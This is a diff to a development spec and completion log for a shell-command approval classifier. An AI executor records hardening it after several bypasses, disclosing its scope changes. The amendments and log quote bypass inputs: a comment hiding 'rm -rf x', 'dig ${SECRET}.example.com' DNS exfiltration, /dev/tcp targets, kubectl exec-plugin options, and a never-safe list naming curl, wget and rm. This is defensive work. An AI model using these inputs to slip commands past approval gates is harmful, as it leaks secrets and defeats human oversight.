@@ -1,7 +1,7 @@
 # Phase 01 — safe-commands: the read-only command classifier
 
 **Milestone:** M51 — One approval gate
-**Status:** in-progress
+**Status:** done
 **Drafted:** 2026-12-17
 **Depends on:** none
 **Estimated diff:** about +600 lines: a new `daemon::approval` module with the classifier (~300) and its tests (~300), plus visibility changes in `sudo.rs`
@@ -13,6 +13,7 @@
 - 2026-12-17 — review → in-progress: bounced on three fail-open paths ([bug-01-1](bugs/bug-01-1.md), [bug-01-2](bugs/bug-01-2.md), [bug-01-3](bugs/bug-01-3.md)).
 - 2026-12-17 — review → in-progress: bounce 2 ([bug-01-4](bugs/bug-01-4.md), [bug-01-5](bugs/bug-01-5.md), [bug-01-6](bugs/bug-01-6.md)).
 - 2026-12-17 — review → in-progress: bounce 3, three fail-open paths ([bug-01-7](bugs/bug-01-7.md), [bug-01-8](bugs/bug-01-8.md), [bug-01-9](bugs/bug-01-9.md)).
+- 2026-12-17 — in-progress → done: architect session takeover (assist 3 of 3), verdict escalated.
 
 ## Goal
 
@@ -119,6 +120,21 @@ When every stage passes, `command_has_sudo(cmd)` decides last: if it is true, th
   - `ip`: the object is one of `addr`, `address`, `a`, `route`, `r`, `link`, `l`, `neigh`, `n`, `rule`. After it comes nothing, or a first word of `show`, `list`, `ls` or `get`. Anything else → `NotListed("ip <object> <word>")`.
 
 **Never safe by omission** (keep them out of the table): `awk`, `sed`, `perl`, `python`, `bash`, `sh`, `less`, `more`, `man`, `vim`, `tee`, `xargs`, `timeout`, `watch`, `nohup`, `nice`, `curl`, `wget`, `rm`, `mv`, `cp`. The tests pin several of them.
+
+
+### Takeover amendments (architect, 2026-12-17)
+
+Bounce 3 found holes one review at a time, so the takeover read the command the way the PTY's interactive bash reads it and closed each family at once. All of these fail closed; none makes a safe command of one that was not.
+
+- **Global rule 0 is the whole text reader** (`read_command_text`, `safe_words.rs`). It joins continuations (outside single quotes and inside double quotes; `$'…'` is an ANSI-C quote whose backslash escapes `'`), and refuses what bash may read differently from the classifier:
+  - a control character other than a newline (readline acts on a tab, a carriage return, an escape) → new variant `Unreadable`, checked right after `Empty`;
+  - a comment (an unquoted `#` that starts a word): bash ends a comment at the newline even after a backslash, and a quote inside one would change how the rest is read (`ls # it's\nrm -rf x` hid the second line) → `Unreadable`;
+  - an unclosed quote, a trailing backslash, or a backslash-newline inside `$'…'` → `Unreadable`;
+  - history expansion beyond Global rule 2's `!`: a `^` at the start of any line, a `!` inside `$'…'` or inside a single-quoted span that crosses a line → `Substitution`; an unquoted `$"…"` (bash expands its translation again) → `Substitution`, not the `DeniedArgument` rule 3(a) named.
+- Global rule 2's `$(` / backtick / `<(` / `>(` check reads the raw text and the joined text.
+- **Redirections:** a named file descriptor (`{fd}>…`, `{fd}<…`) assigns a shell variable → `Redirection`. An input target bash opens as a socket (`/dev/tcp/…`, `/dev/udp/…`, or any `/dev/…` target holding a `$`) → `Redirection`.
+- **Built-in table, data leaving the host** (to confirm with the PE at close): the Network row (`dig`, `host`, `nslookup`, `ping`) is removed. `dig ${SECRET}.example.com` sent an unmasked variable off the host with no prompt. `getent` is no longer Plain: it refuses the `hosts` / `ahosts*` databases. `kubectl` refuses `-s…`, `--server`, `--token`, `--kubeconfig` (an exec credential plugin runs code), `--cache-dir`, `--log-file`, `--log-dir`, `--profile`, `--profile-output` and `--output-directory`. `systemctl` refuses `-H` / `--host` / `-M` / `--machine`. `rg` refuses `--hostname-bin`.
+- **Placement:** the per-command checks moved to `src/daemon/approval/safe_commands.rs`, a child of `safe.rs` like `safe_table.rs`, which kept `safe.rs` under the 800-line cap.
 
 ## Closed file list
 
@@ -263,17 +279,17 @@ When every stage passes, `command_has_sudo(cmd)` decides last: if it is true, th
 ## Acceptance criteria (each fails today unless marked; run each from `bash -c '…'`, once)
 
 1. `for t in read_only_commands_are_safe unsafe_commands_name_their_reason an_added_command_is_safe_with_any_arguments an_added_subcommand_covers_only_that_prefix a_removed_builtin_is_not_safe remove_wins_over_add added_commands_still_obey_the_global_rules an_added_entry_with_a_path_is_ignored not_safe_reasons_read_as_sentences; do grep -qE "fn $t\b" src/daemon/approval/safe_tests.rs 2>/dev/null || echo "missing: $t"; done` prints nothing.
-2. `cargo test --lib daemon::approval::safe 2>&1 | grep 'test result'` prints one line that contains `ok. 17 passed` (re-pinned at bounce 3; today `14 passed`).
+2. `cargo test --lib daemon::approval::safe 2>&1 | grep 'test result'` prints one line that contains `ok. 18 passed` (re-pinned at bounce 3, then at the architect takeover for `the_shell_reads_the_command_as_classified`).
 3. `grep -c '^pub mod approval;' src/daemon/mod.rs` prints `1`.
 4. `git diff -U0 d58f15cf -- src/daemon/utils/sudo.rs | grep '^+' | grep -v '^+++' | grep -vc 'pub(crate)'` prints `0`. This is preservation: `sudo.rs` changes visibility only.
 5. `cargo test --lib sudo_detect 2>&1 | grep 'test result'` contains `ok.` (preservation).
-6. `git diff --name-only d58f15cf | grep -vE '^(src/daemon/utils/sudo\.rs|src/daemon/mod\.rs|src/daemon/approval/(mod|safe|safe_table|safe_words|safe_tests)\.rs|docs/dev/NEXT\.md|docs/dev/milestones/M51-approvals/(README|phase-01-safe-commands|bugs/bug-01-[0-9]+)\.md)$'` prints nothing.
+6. `git diff --name-only d58f15cf | grep -vE '^(src/daemon/utils/sudo\.rs|src/daemon/mod\.rs|src/daemon/approval/(mod|safe|safe_commands|safe_table|safe_words|safe_tests)\.rs|docs/dev/NEXT\.md|docs/dev/milestones/M51-approvals/(README|phase-01-safe-commands|bugs/bug-01-[0-9]+)\.md)$'` prints nothing.
 7. `cargo test 2>&1 | grep 'test result' | grep -vc 'ok\.'` prints `0` (preservation).
 8. (Bounce 1) `for t in redirections_outside_the_allowed_forms_are_refused redirection_targets_and_parentheses_are_not_arguments option_values_and_abbreviations_fail_closed; do grep -qE "fn $t\b" src/daemon/approval/safe_tests.rs 2>/dev/null || echo "missing: $t"; done` prints nothing (today: three `missing:` lines).
 9. (Bounce 1) `grep -c 'kubectl prod' src/daemon/approval/safe_tests.rs` prints `0` (today `1`).
 10. (Bounce 2) `for t in an_ampersand_before_input_redirection_is_background argument_expansions_fail_closed; do grep -qE "fn $t\b" src/daemon/approval/safe_tests.rs 2>/dev/null || echo "missing: $t"; done` prints nothing (today: two `missing:` lines).
 11. (Bounce 2) `test -e src/daemon/approval/table.rs && echo table.rs; test -e src/daemon/approval/safe_table.rs || echo missing` prints nothing (today `table.rs` and `missing`). Criterion 6 must also print nothing (today it prints `src/daemon/approval/table.rs`).
-12. (Bounce 3) `for t in line_continuations_are_removed_before_every_rule dollar_forms_are_checked_on_targets_and_added_commands history_expansion_fails_closed; do grep -qE "fn $t\b" src/daemon/approval/safe_tests.rs 2>/dev/null || echo "missing: $t"; done` prints nothing (today: three `missing:` lines).
+12. (Bounce 3; the fourth name added at the takeover) `for t in line_continuations_are_removed_before_every_rule dollar_forms_are_checked_on_targets_and_added_commands history_expansion_fails_closed the_shell_reads_the_command_as_classified; do grep -qE "fn $t\b" src/daemon/approval/safe_tests.rs 2>/dev/null || echo "missing: $t"; done` prints nothing (today: three `missing:` lines).
 
 ## Authorizations
 
@@ -790,3 +806,75 @@ kill: (-2935279): No such process
 **Commit:** df4722547539fa81a5220e2cfce9b3e3e50dcbb7
 
 **Notes:** server-authored completion entry (executor no longer owns the bookkeeping tail; see M27 phase-03).
+
+### 2026-12-17 — architect takeover (assist 3 of 3): bug-01-7, bug-01-8, bug-01-9 and the rest of the shell-reading family
+
+**Executor:** Claude Opus 5.5 (direct, session takeover)
+
+Bounce 3 was the same class of failure as bounces 1 and 2: the spec was right, but holes were found one review at a time. So the takeover read the command the way the PTY's interactive bash reads it, closed each family at once, and probed adversarially before self-completing. See "Takeover amendments" above for the rules.
+
+- **bug-01-7:** `read_command_text` (`safe_words.rs`) joins continuations across the whole command, with the quote states bash uses (single, double, ANSI-C), before every rule. The global substitution check reads both the raw and the joined text.
+- **bug-01-8:** `scan_stage` returns the input-redirection targets beside the words. Rule (a) runs on the arguments and the targets before `remove` / `add` / the table.
+- **bug-01-9:** a `!` outside single quotes is `Substitution`, and so are `^` at a line start, `!` in `$'…'` or in a multi-line single-quoted span, and an unquoted `$"…"`.
+- **Found by probing, closed here:**
+  - comments hid a second line (`ls # it's\nrm -rf x` was `Ok`);
+  - control characters, unclosed quotes and a trailing backslash;
+  - `{fd}>` named descriptors;
+  - `/dev/tcp` input targets;
+  - DNS and credential egress (`dig ${SECRET}.example.com`, `kubectl --server`, `--kubeconfig` exec plugins, `systemctl -H`, `getent hosts`);
+  - `rg --hostname-bin`.
+- **New variant:** `NotSafe::Unreadable`. **New file:** `safe_commands.rs`, the per-command checks moved out of `safe.rs` to stay under the 800-line cap.
+- **New test:** `the_shell_reads_the_command_as_classified`, beside the three bug-named tests.
+
+**Acceptance criteria** (each run once from `bash -c`):
+
+1. Printed nothing.
+2. `test result: ok. 18 passed; 0 failed; 0 ignored; 0 measured; 4755 filtered out`
+3. `1`
+4. `0`
+5. `test result: ok. 17 passed; 0 failed; 0 ignored; 0 measured; 4756 filtered out`
+6. Printed nothing. `safe_commands.rs` was added to the closed list at the takeover.
+7. `cargo test`: every `test result:` line is `ok.`; the lib line is `ok. 4763 passed; 0 failed; 10 ignored`.
+8. Printed nothing.
+9. `0`
+10. Printed nothing.
+11. Printed nothing.
+12. Printed nothing.
+
+**Mutations** (each run once; files restored from a scratch copy and checked identical with `diff -r`):
+
+- Global rules on the raw text, continuations joined per stage only (bug-01-7):
+  - `test daemon::approval::safe::tests::line_continuations_are_removed_before_every_rule ... FAILED`
+  - `test result: FAILED. 18 passed; 1 failed`
+- `add` checked before rule (a) (bug-01-8, 1):
+  - `test daemon::approval::safe::tests::dollar_forms_are_checked_on_targets_and_added_commands ... FAILED` (and `remove_wins_over_add`, since the mutation also put `add` before `remove`)
+  - `test result: FAILED. 17 passed; 2 failed`
+- Rule (a) skipped on input targets (bug-01-8, 2):
+  - `test daemon::approval::safe::tests::dollar_forms_are_checked_on_targets_and_added_commands ... FAILED`
+  - `test result: FAILED. 18 passed; 1 failed`
+- The `!` check dropped (bug-01-9):
+  - `test daemon::approval::safe::tests::history_expansion_fails_closed ... FAILED` (and `the_shell_reads_the_command_as_classified`)
+  - `test result: FAILED. 17 passed; 2 failed`
+
+**Gates:**
+
+- `cargo fmt --all -- --check` exits 0.
+- `cargo build` is clean.
+- `cargo clippy --all-targets --all-features -- -D warnings` exits 0.
+- `cargo test` is all `ok.`; `hygiene` 16 passed, `layering` 13 passed.
+
+**Leak checks:**
+
+- `find ~/.daemoneye -newer <marker>` lists only `etc/config.toml`, with mtime 17:36 PST. That is before this takeover's test runs and is the user's live daemon, as at the earlier reviews.
+- `sbx ls --json` shows only the user's own `de-shell-*` sandbox.
+
+### Review verdict — 2026-12-17
+
+- **Verdict:** escalated
+- **Bounces:** 3 (bug-01-1..3, bug-01-4..6, bug-01-7..9)
+- **Executor:** GLM-5.3-Flash for dispatches 1–3, then Claude Opus 5.5 (direct, session takeover)
+- **Scope deviations:**
+  - the takeover amendments above: a new `Unreadable` variant, a new `safe_commands.rs`, the Network row removed and denied words added;
+  - criterion 2 re-pinned to 18;
+  - criterion 6 widened to `safe_commands.rs`.
+- **Calibration:** a classifier for an attacker-shaped input is a poor fit for review-driven discovery. Each bounce found the next expansion family the spec had not named. The next phase of this kind should name the reader's whole input model up front, which here is the interactive bash's line reading: continuations, quotes, history, comments, control characters, and redirection targets.
